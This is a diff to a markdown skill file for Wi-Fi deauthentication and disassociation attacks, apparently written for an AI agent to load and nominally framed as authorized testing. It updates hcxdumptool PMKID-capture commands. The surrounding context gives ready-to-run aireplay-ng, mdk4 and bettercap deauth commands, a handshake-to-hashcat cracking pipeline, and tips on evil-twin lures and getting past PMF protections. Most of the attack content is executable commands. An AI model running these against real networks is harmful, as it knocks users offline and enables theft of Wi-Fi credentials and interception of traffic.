@@ -1,7 +1,7 @@
 ---
 name: godmode-deauth-disassoc
 description: "802.11 deauthentication and disassociation attacks for authorized Wi-Fi testing: targeted and broadcast deauth/disassoc frame injection to force client disconnects, drive WPA/WPA2 4-way handshake capture for offline cracking, enable evil-twin/karma reconnects, and stress-test availability. Covers aireplay-ng, mdk4, bettercap, and hostapd-mana workflows; how 802.11w Protected Management Frames (PMF/MFP) and WPA3 defeat classic deauth and the residual beacon/CSA/SA-Query and unprotected-frame tricks; plus SSID-confusion (CVE-2023-52424) as a reconnect lure. Load when you need to deauth a client, capture a handshake, test PMF enforcement, or assess Wi-Fi availability/DoS resilience within scope."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "Wi-Fi (802.11) management frames — clients and access points"
@@ -77,6 +77,9 @@ sources:
   - title: "hcxdumptool/hcxtools — PMKID & handshake capture (ZerBea)"
     url: "https://github.com/ZerBea/hcxtools"
     kind: tool
+  - title: "hcxdumptool example workflow (BPF scoping, rcascan, 7.x)"
+    url: "https://github.com/ZerBea/hcxdumptool/blob/master/docs/example.md"
+    kind: docs
 ---
 
 # Deauthentication & Disassociation — 802.11 Management-Frame Attacks
@@ -149,7 +152,10 @@ A targeted deauth (`-c <client>`) is quieter and far more reliable than broadcas
 
 ```bash
 # PMKID (RSN) capture needs no client and no deauth — much stealthier & PMF-safe
-sudo hcxdumptool -i wlan0mon -o dump.pcapng --enable_status=1
+# hcxdumptool 6.3+/7.x: plain interface (no airmon), scope by BPF; its default mode also sends
+# disassociation frames, so add --disable_disassociation to stay deauth-free
+hcxdumptool --bpfc="wlan addr1 aabbccddeeff or wlan addr2 aabbccddeeff or wlan addr3 aabbccddeeff or type mgt subtype probereq" > scope.bpf
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --disable_disassociation --bpf=scope.bpf -w dump.pcapng
 # then convert for hashcat mode 22000:
 hcxpcapngtool -o hash.22000 dump.pcapng
 ```
@@ -226,9 +232,9 @@ sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
 sudo mdk4 wlan0mon d -b blacklist.txt -c 6
 
 # --- clientless PMKID (PMF-safe, no deauth) — ALWAYS TRY FIRST ---
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1               # modern flag set
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --disable_disassociation --bpf=scope.bpf -w dump.pcapng   # scope.bpf from --bpfc
 hcxpcapngtool -o hash.22000 dump.pcapng                          # hashcat -m 22000
-hcxhashtool -i hash.22000 --essid-list                           # list ESSIDs captured
+hcxhashtool -i hash.22000 --info=stdout                          # inventory ESSIDs captured
 
 # --- bettercap deauth + handshake (exclude self to avoid self-deauth) ---
 sudo bettercap -iface wlan0 -eval "wifi.recon on; set wifi.deauth.skip <YOUR-MAC>; \
@@ -286,7 +292,7 @@ sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x08' \
 |---|---|---|---|
 | 2024-05 | **SSID Confusion (CVE-2023-52424)** | 802.11 standard, enterprise + home | SSID not authenticated in 4-way handshake → trick client onto a different-named net; can auto-disable VPNs. Vanhoef/Top10VPN. Use as a reconnect/MitM lure. |
 | 2024-12 | **WPA3-Transition password recovery via captive portal + social-engineering** | WPA3-Transition SSIDs **without PMF** | arXiv 2412.15381 — transition-mode downgrade still practical when PMF not enforced; deauth remains the migration lever on the legacy leg |
-| ongoing | **PMKID clientless capture** (hcxdumptool `--rds=1` → hashcat `-m 22000`) | WPA2/WPA3-PSK APs exposing PMKID in M1 | no deauth, PMF-safe; prefer over deauth for handshake capture |
+| ongoing | **PMKID clientless capture** (hcxdumptool `--disable_disassociation --bpf=` → hashcat `-m 22000`) | WPA2-PSK APs (incl. the WPA2 leg of WPA3-transition) exposing PMKID in M1; a WPA3-SAE PMKID is not crackable this way | no deauth, PMF-safe; prefer over deauth for handshake capture |
 | ongoing | **PMF/WPA3 blocks classic deauth** | WPA3-SAE / PMF-required nets | measurement studies confirm deauth fails with PMF; pivot to unprotected frames or PMKID |
 | ongoing | **CSA-beacon / beacon-flood** soft DoS | PMF nets with permissive clients | vendor-dependent; validate per client, do not assume |
 
@@ -330,7 +336,7 @@ sudo tshark -i wlan0mon -Y 'wlan.fc.type_subtype==0x0c || wlan.fc.type_subtype==
 # 1. recon + PMF check
 sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w cap wlan0mon
 # 2. clientless first (PMF-safe)
-sudo hcxdumptool -i wlan0mon -o dump.pcapng --enable_status=1
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --disable_disassociation --bpf=scope.bpf -w dump.pcapng   # scope.bpf via --bpfc
 hcxpcapngtool -o hash.22000 dump.pcapng
 # 3. targeted deauth -> handshake (non-PMF)
 sudo aireplay-ng --deauth 5 -a AA:BB:CC:DD:EE:FF -c 11:22:33:44:55:66 wlan0mon
@@ -358,3 +364,4 @@ sudo mdk4 wlan0mon d -c 6
 - WPA3-Transition downgrade (captive portal) — arXiv 2412.15381 (2024-12) — https://arxiv.org/abs/2412.15381
 - Nzyme WiFi defense / WIDS — https://www.nzyme.org/ ; Kismet — https://www.kismetwireless.net/
 - Full command set: [`arsenal.md`](arsenal.md) ; PMF/patch-state bypass set: [`bypasses.md`](bypasses.md)
+- hcxdumptool example workflow (BPF scoping, rcascan, 7.x) — https://github.com/ZerBea/hcxdumptool/blob/master/docs/example.md
